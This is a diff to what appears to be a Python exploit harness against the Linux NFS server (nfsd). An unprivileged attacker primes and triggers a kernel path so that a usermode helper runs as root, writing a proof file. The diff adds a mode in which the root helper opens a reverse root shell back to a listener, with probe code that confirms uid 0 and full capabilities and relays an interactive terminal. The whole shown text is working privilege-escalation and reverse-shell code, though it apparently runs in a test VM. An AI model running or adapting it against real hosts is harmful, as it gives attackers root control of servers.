@@ -71,14 +71,26 @@ WHAT THIS FILE IS
     8. close(X) -> root helper.  Proof: /srv/nfs/shared/p (written by the
        helper, uid 0, in the VM initial namespaces).
 
+  PAYLOAD MODES (TF_PAYLOAD)
+    id     default.  The helper writes the proof file; the run is scored on it.
+    shell  the helper ALSO hands over a reverse root shell to the harness
+           (listener in this process, /tmp/tf_shell picks host/port).  The
+           run is scored on uid=0/CapEff inside that shell.  The shell is
+           spawned from call_usermodehelper_exec_work; the nfsd worker that
+           called the callback stays blocked on it (no re-entry storm).
+           TF_SHELL_TIMEOUT seconds to accept/probe; TF_SHELL_INTERACTIVE=1
+           relays our stdin/stdout to it.
+
+  The ATTACK path needs no privilege: connect, prime, vote, forge, trigger.
   TF_KC=1 only INSTRUMENTS (reads /proc/kcore + /proc/kallsyms before
   zf_exploit3 installs its hooks) and scores every step; it never feeds a
   decision.
 
 USAGE
-  sudo -n TF_KC=1 BOOT_ID=b1 python3 ./tf_live_endgame.py 10.0.3.50 2049 endgame
-  sudo -n BOOT_ID=b1 python3 ./tf_live_endgame.py 10.0.3.50 2049 endgame
-  sudo -n BOOT_ID=m1 python3 ./tf_live_endgame.py 10.0.3.50 2049 march
+  BOOT_ID=b1 python3 ./tf2_endgame2.py 10.0.3.50 2049 endgame
+  BOOT_ID=s1 TF_PAYLOAD=shell python3 ./tf2_endgame2.py 10.0.3.50 2049 endgame
+  sudo -n TF_KC=1 BOOT_ID=b1 python3 ./tf2_endgame2.py 10.0.3.50 2049 endgame
+  experiments/tf2_drive.sh i60 endgame              # VM + payload + artefact pull
 """
 import json
 import os
@@ -119,6 +131,16 @@ SAC = os.environ.get("SAC", "1") not in ("0", "no", "false")
 ANCHOR = int(os.environ.get("ANCHOR", "0x60"), 0)
 PROOF = os.environ.get("TF_PROOF", "/srv/nfs/shared/p")
 CMD = os.environ.get("TF_CMD", "/srv/nfs/shared/x")
+# id mode writes the proof file; shell mode ALSO hands an interactive root
+# shell back to the attacker (the payload script reads /tmp/tf_shell).
+PAYLOAD = os.environ.get("TF_PAYLOAD", "id")              # id | shell
+SHELL_LISTEN = os.environ.get("TF_SHELL_BIND", "0.0.0.0")
+SHELL_CONNECT = os.environ.get("TF_SHELL_HOST", "127.0.0.1")
+SHELL_PORT = int(os.environ.get("TF_SHELL_PORT", "0"))
+SHELL_CFG = os.environ.get("TF_SHELL_CFG", "/tmp/tf_shell")
+SHELL_TIMEOUT = float(os.environ.get("TF_SHELL_TIMEOUT", "20"))
+SHELL_INTERACTIVE = os.environ.get("TF_SHELL_INTERACTIVE", "0") in (
+    "1", "yes", "true")
 NAME_BUDGET = int(os.environ.get("TF_NAME_BUDGET", "64"))
 STRICT_MARCH = os.environ.get("TF_MARCH_STRICT", "1") in ("1", "yes", "true")
 MARCH_BUDGET = int(os.environ.get("TF_MARCH_BUDGET", "256"))
@@ -1560,6 +1582,97 @@ def vote_window(blob, ch, tag=""):
     return sl, info
 
 
+def shell_arm():
+    """Listen for the reverse root shell and tell the payload where to call.
+
+    The helper (/srv/nfs/shared/x) reads /tmp/tf_shell, written here by the
+    UNPRIVILEGED attacker, so the target host/port is chosen per run without
+    any root action on the attacker side."""
+    import socket as _sock
+    ls = _sock.socket(_sock.AF_INET, _sock.SOCK_STREAM)
+    ls.setsockopt(_sock.SOL_SOCKET, _sock.SO_REUSEADDR, 1)
+    ls.bind((SHELL_LISTEN, SHELL_PORT))
+    ls.listen(8)
+    port = ls.getsockname()[1]
+    with open(SHELL_CFG, "w") as fh:
+        fh.write("%s %d\n" % (SHELL_CONNECT, port))
+    os.chmod(SHELL_CFG, 0o644)
+    rec("shell_arm", listen="%s:%d" % (SHELL_LISTEN, port),
+        connect="%s:%d" % (SHELL_CONNECT, port), cfg=SHELL_CFG)
+    log("[SH] root shell will call back to %s:%d (cfg %s)"
+        % (SHELL_CONNECT, port, SHELL_CFG))
+    return ls, port
+
+
+SHELL_PROBE = ("id; grep -E '^(Uid|Gid|CapEff):' /proc/self/status; "
+               "uname -r; echo __TF2_SHELL_OK__\n")
+
+
+def _tty_relay(c):
+    import select
+    import sys as _sys
+    while True:
+        r, _w, _x = select.select([_sys.stdin, c], [], [], 300)
+        if c in r:
+            d = c.recv(4096)
+            if not d:
+                return
+            _sys.stdout.write(d.decode("utf-8", "replace"))
+            _sys.stdout.flush()
+        if _sys.stdin in r:
+            line = _sys.stdin.readline()
+            if not line:
+                return
+            c.sendall(line.encode())
+
+
+def shell_take(ls, timeout=None):
+    """Accept the callback, prove it is uid 0, optionally hand over the tty."""
+    timeout = SHELL_TIMEOUT if timeout is None else timeout
+    ls.settimeout(timeout)
+    try:
+        c, peer = ls.accept()
+    except OSError as exc:
+        rec("shell", accepted=False, why=str(exc)[:120])
+        return None
+    out = b""
+    try:
+        c.settimeout(max(3.0, timeout))
+        c.sendall(SHELL_PROBE.encode())
+        t0 = time.time()
+        while time.time() - t0 < timeout:
+            try:
+                d = c.recv(4096)
+            except OSError:
+                break
+            if not d:
+                break
+            out += d
+            if b"__TF2_SHELL_OK__" in out:
+                break
+    except OSError as exc:
+        rec("shell_io_error", error=str(exc)[:120])
+    text = out.decode("utf-8", "replace")
+    root = "uid=0" in text and "CapEff:\t000001ffffffffff" in text
+    rec("shell", accepted=True, peer="%s:%d" % (peer[0], peer[1]), uid0=root,
+        output=text[-1500:])
+    stage("shell", root, bytes=len(out))
+    log("[SH] root shell from %s:%d (uid0=%s):\n%s"
+        % (peer[0], peer[1], root, text.strip()[:800]))
+    if SHELL_INTERACTIVE:
+        log("[SH] handing over stdin/stdout (EOF to leave)")
+        try:
+            c.settimeout(None)
+            _tty_relay(c)
+        except Exception as exc:                            # noqa: BLE001
+            rec("shell_tty_error", error=str(exc)[:120])
+    try:
+        c.close()
+    except OSError:
+        pass
+    return text
+
+
 def cand_is_armed(trips, t):
     """Would the end-game store ON the armed successor `t`?"""
     for c in trips:
@@ -1866,6 +1979,7 @@ def run_endgame(ch, args):
     if NO_TRIGGER:
         rec("trigger", skipped=True)
         return 0
+    ls = shell_arm()[0] if PAYLOAD == "shell" else None
     log("[T] closing socket X (XPT_CLOSE -> svc_delete_xprt -> call_xpt_users)")
     X.close()
     t_trig = time.time()
@@ -1881,13 +1995,18 @@ def run_endgame(ch, args):
             if txt:
                 proof = txt
                 break
+    sh_text = shell_take(ls) if ls is not None else None
     rec("trigger", closed=True, latency=round(time.time() - t_trig, 3),
-        proof=proof)
+        proof=proof, shell=bool(sh_text))
     stage("trigger", bool(proof))
     [s.close() for s in NM]
     GX.close()
     if proof:
         log("[ROOT] proof:\n%s" % proof)
+    if ls is not None:
+        ok = bool(proof) and bool(sh_text) and "uid=0" in sh_text
+        log("[SH] shell mode: %s" % ("ROOT SHELL OK" if ok else "FAILED"))
+        return 0 if ok else 7
     return 0 if proof else 7
 
 
